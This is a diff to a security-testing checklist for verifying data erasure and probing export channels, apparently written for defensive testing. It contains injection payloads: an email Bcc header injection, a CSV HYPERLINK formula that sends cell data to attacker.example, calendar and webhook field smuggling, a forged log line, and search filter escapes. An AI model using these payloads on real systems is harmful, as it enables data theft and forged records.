@@ -36,7 +36,7 @@ The request sequence that proves a gap:
 4. Ask for the record again through each place a request can reach: by id, through search, through the cache or the route a cache serves, through any derived copy.
 5. Any answer that still returns the data, or part of it, is a gap.
 
-Done when each place has a result: removed, still there (a gap), or not used for this data.
+When the project has no erase path, write `not reachable — no erase` for every place and move on. Done when each place has a result: removed, still there (a gap), not used for this data, or `not reachable — no erase`.
 
 ## Exit channels
 
@@ -52,7 +52,7 @@ The channels, with the injection value to try in each:
 - **Feeds** (RSS, Atom, JSON feeds): a value with `<` and `&`; also check private records stay out of public feeds.
 - **Email:** in the body, the page payload; in a subject, sender name or reply-to, a value with a line break followed by `Bcc: attacker@example.com`. No new header may appear.
 - **CSV and spreadsheet exports:** `=HYPERLINK("https://attacker.example/?d="&A1)` and values starting with `+`, `-`, `@`, a tab or a carriage return; the cell must not start with a formula character.
-- **Calendar files:** a value with a line break followed by `ATTENDEE:mailto:attacker@example.com`, and a value longer than 75 bytes. No new property may appear, and long lines must be folded.
+- **Calendar files:** a value with a line break followed by `ATTENDEE:mailto:attacker@example.com`, and values holding `;` or `,`. Line breaks, `;` and `,` in a value must be escaped, so no new property or parameter appears.
 - **Webhooks:** for the leak probe, set a webhook URL you control as a user in another account, then create a record as the owner; the record must not arrive. For injection, store `"},"event":"account.deleted` and a value with a line break followed by `X-Injected: 1`; the delivered body must hold it as one string, and no new header may appear.
 - **Logs and error reports:** for the leak probe, trigger an error while handling the record; personal data or secrets must not appear in the log line or the error report. For injection, store `x` followed by a line break and `2026-01-01 INFO admin signed in`; the log must show it inside one entry, with the line break escaped, not as a second entry.
 - **Search indexes and caches:** for the leak probe, search as a user in another account for a word only the record holds, and request the cached route as another user and signed out. For injection, the risk is in the query the caller sends, not the stored value: as a user in another account, search with a query that tries to escape the account filter, such as `x OR owner:*`, `*`, or a field prefix that names the account or owner field. No record from another account may come back; query syntax the search supports on purpose is fine. For a cached route, store the page payload and check the cached page shows it as text.
